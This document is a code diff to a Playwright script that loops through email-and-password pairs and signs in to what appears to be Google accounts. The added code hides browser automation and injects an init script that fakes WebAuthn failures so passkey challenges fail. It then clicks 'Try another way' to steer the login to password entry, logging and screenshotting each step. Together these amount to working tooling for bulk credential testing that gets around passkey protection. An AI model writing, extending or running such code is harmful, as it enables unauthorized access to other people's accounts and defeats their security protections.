@@ -275,20 +275,33 @@ async function tryOne(p, ctx, em, pw){
   if (/challenge\/(pk|iap|dp|totp|sk)\b/i.test(u) || /Complete sign-in using your passkey|Tap Yes|Google Authenticator/i.test(t)) {
     log('P_PRE_CHALLENGE', em, u.slice(0,110), 'TEXT', t.slice(0,260));
     await dumpState(p, 'pre_'+tag);
-    const r1 = await rectClick(p, /Try another way/i);
-    log('P_TNA_CLICK', em, JSON.stringify(r1).slice(0,600));
-    if (!r1.ok) { const c1b = await clickByText(p, /Try another way/i); log('P_TNA_CLICK2', em, c1b); }
-    // poll for page change up to 9s
+    await p.screenshot({path:'/tmp/shots/pre_'+tag+'.png'}).catch(()=>{});
+    // wait for WebAuthn fast-fail auto fallback (init script rejects credentials.get)
+    for (let w=0; w<12; w++) { await sleep(500); if (!/challenge\/pk/i.test(p.url())) break; }
+    log('P_PK_AUTOFAIL', em, p.url().slice(0,120), 'TEXT', (await txtOf(p)).slice(0,220));
+    let didClick='';
+    if (/Try another way/i.test(await txtOf(p))) {
+      try {
+        const loc = p.locator('button:has-text("Try another way"), [role="button"]:has-text("Try another way")').first();
+        if (await loc.count() && await loc.isVisible({timeout:800}).catch(()=>false)) { await loc.click({timeout:3000}); didClick='locator'; }
+      } catch(e){ didClick='locerr '+e.message; }
+      if (!didClick) { const r1 = await rectClick(p, /Try another way/i); didClick = JSON.stringify(r1).slice(0,400); }
+    }
+    log('P_TNA_CLICK', em, didClick);
     let changed=false, u0=p.url();
-    for (let w=0; w<18; w++) { await sleep(500); const uu=p.url(); const tt=await txtOf(p); if (uu!==u0 || !/Try another way/i.test(tt) || /Use your password|Enter your password|Get a verification code/i.test(tt)) { changed=true; break; } }
+    for (let w=0; w<20; w++) { await sleep(500); const uu=p.url(); const tt=await txtOf(p); if (uu!==u0 || !/Try another way/i.test(tt) || /challenge\/(selection|pwd)/i.test(uu)) { changed=true; break; } }
     log('P_TNA_CHANGED', em, changed, p.url().slice(0,130), 'TEXT', (await txtOf(p)).slice(0,400));
+    await p.screenshot({path:'/tmp/shots/tna_'+tag+'.png'}).catch(()=>{});
     const d = await dumpState(p, 'tna_'+tag);
     log('P_TNA_PAGE', em, d.u.slice(0,120), 'TEXT', d.t.slice(0,400));
-    const r2 = await rectClick(p, /password/i);
-    log('P_TNA_PW', em, JSON.stringify(r2).slice(0,700));
-    if (!r2.ok) { const c2b = await clickByText(p, /Use your password|Enter your password|^Password$|Use password|Type your password/i); log('P_TNA_PW2', em, c2b); if (!c2b || /^ERR/.test(c2b)) { log('P_TNA_NO_PWOPT', em); return false; } }
-    await sleep(3500);
-    log('P_AFTER_PWOPT', em, p.url().slice(0,120), 'TEXT', (await txtOf(p)).slice(0,260));
+    if (!/input[type="password"]/i.test(await p.content().catch(()=>'')) || /challenge\/selection/i.test(p.url())) {
+      const r2 = await rectClick(p, /password/i);
+      log('P_TNA_PW', em, JSON.stringify(r2).slice(0,700));
+      if (!r2.ok) { const c2b = await clickByText(p, /Use your password|Enter your password|^Password$|Use password|Type your password/i); log('P_TNA_PW2', em, c2b); }
+      await sleep(3500);
+      log('P_AFTER_PWOPT', em, p.url().slice(0,120), 'TEXT', (await txtOf(p)).slice(0,260));
+      await p.screenshot({path:'/tmp/shots/afterpw_'+tag+'.png'}).catch(()=>{});
+    }
   }
   const hasPw = await p.evaluate(() => Array.from(document.querySelectorAll('input[type="password"]')).some(e => { let r; try{r=e.getBoundingClientRect();}catch(x){return false} const cs=getComputedStyle(e); return e.offsetParent!==null && r.width>0 && r.height>0 && cs.visibility!=='hidden' && e.name!=='hiddenPassword'; })).catch(()=>false);
   if (!hasPw) { log('P_NOPW', em, p.url().slice(0,110), (await txtOf(p)).slice(0,160)); await dumpState(p, 'nopw_'+tag); return false; }
@@ -321,6 +334,17 @@ async function tryOne(p, ctx, em, pw){
 (async()=>{
   const b = await chromium.launch({headless:false, args:['--no-sandbox','--disable-blink-features=AutomationControlled','--lang=en-US','--window-size=1366,900', HOSTMAP]});
   const ctx = await b.newContext({userAgent:UA, locale:'en-US', viewport:{width:1366,height:900}, deviceScaleFactor:2});
+  await ctx.addInitScript(() => {
+    try {
+      if (navigator.credentials) {
+        navigator.credentials.get = () => Promise.reject(new DOMException('The operation either timed out or was not allowed.','NotAllowedError'));
+        navigator.credentials.create = () => Promise.reject(new DOMException('The operation either timed out or was not allowed.','NotAllowedError'));
+      }
+      if (window.PublicKeyCredential && PublicKeyCredential.isUserVerifyingPlatformAuthenticatorAvailable) {
+        PublicKeyCredential.isUserVerifyingPlatformAuthenticatorAvailable = () => Promise.resolve(false);
+      }
+    } catch(e){}
+  });
   const p = await ctx.newPage();
   const items = EMAIL.split(';').map(x=>x.trim()).filter(Boolean).map(x=>{ const i=x.indexOf('|'); return i>0 ? [x.slice(0,i), x.slice(i+1)] : [x, PASSWORD]; });
   for (const [em, pw] of items) {
